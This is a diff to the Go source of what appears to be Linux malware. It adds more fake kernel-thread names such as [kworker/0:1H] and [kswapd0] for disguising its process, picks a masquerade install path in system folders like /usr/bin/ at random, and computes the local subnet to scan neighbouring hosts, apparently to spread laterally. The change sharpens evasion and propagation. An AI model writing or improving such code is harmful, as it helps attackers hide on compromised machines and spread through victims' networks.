@@ -1,6 +1,7 @@
 package common
 
 import (
+	"crypto/rand"
 	"fmt"
 	"net"
 	"os"
@@ -74,14 +75,35 @@ func SelfCopy(dst string) error {
 
 func RandomExeName() string {
 	names := []string{
-		"[kworker/u256+0]",
+		"[kworker/u256:0]",
 		"[kworker/0:0]",
+		"[kworker/0:1H]",
+		"[kworker/1:2]",
+		"[kworker/u8:0]",
 		"[jbd2/dm-0-8]",
+		"[jbd2/sda1-8]",
+		"[jbd2/sda2-8]",
 		"[kthrotld/0]",
 		"[kdevtmpfs]",
 		"[btrfs-worker]",
+		"[bioset]",
+		"[kblockd]",
+		"[ata_sff]",
+		"[scsi_eh_0]",
+		"[md_misc]",
+		"[kswapd0]",
+		"[ksoftirqd/0]",
+		"[migration/0]",
+		"[rcu_preempt]",
+		"[irq/16-ahci]",
+		"[xfsalloc]",
+		"[xfs_mru_cache]",
+		"[loop0]",
+		"[nfsd]",
 	}
-	return names[time.Now().UnixNano()%int64(len(names))]
+	b := make([]byte, 1)
+	rand.Read(b)
+	return names[int(b[0])%len(names)]
 }
 
 func MasqueradePath() string {
@@ -90,7 +112,9 @@ func MasqueradePath() string {
 		"/usr/lib/apt/",
 		"/usr/bin/",
 	}
-	base := dirs[time.Now().UnixNano()%int64(len(dirs))]
+	b := make([]byte, 1)
+	rand.Read(b)
+	base := dirs[int(b[0])%len(dirs)]
 	os.MkdirAll(base, 0755)
 	return filepath.Join(base, RandomExeName())
 }
@@ -119,7 +143,37 @@ func GetLocalIPs() []string {
 	return ips
 }
 
+// CIDRFromIP returns the CIDR for the interface that holds ip, using
+// the real subnet mask instead of assuming /24. Falls back to /24 when
+// the mask cannot be determined. Caps at /20 to avoid hour-long scans.
 func CIDRFromIP(ip string) string {
+	target := net.ParseIP(ip)
+	if target == nil {
+		return ""
+	}
+	ifaces, err := net.Interfaces()
+	if err != nil {
+		return fallbackCIDR(ip)
+	}
+	for _, ifi := range ifaces {
+		addrs, err := ifi.Addrs()
+		if err != nil {
+			continue
+		}
+		for _, a := range addrs {
+			if ipnet, ok := a.(*net.IPNet); ok && ipnet.IP.Equal(target) {
+				ones, _ := ipnet.Mask.Size()
+				if ones < 20 {
+					ones = 20 // cap to avoid scanning 65k+ hosts
+				}
+				return fmt.Sprintf("%s/%d", ipnet.IP.Mask(ipnet.Mask).String(), ones)
+			}
+		}
+	}
+	return fallbackCIDR(ip)
+}
+
+func fallbackCIDR(ip string) string {
 	parts := strings.Split(ip, ".")
 	if len(parts) != 4 {
 		return ""
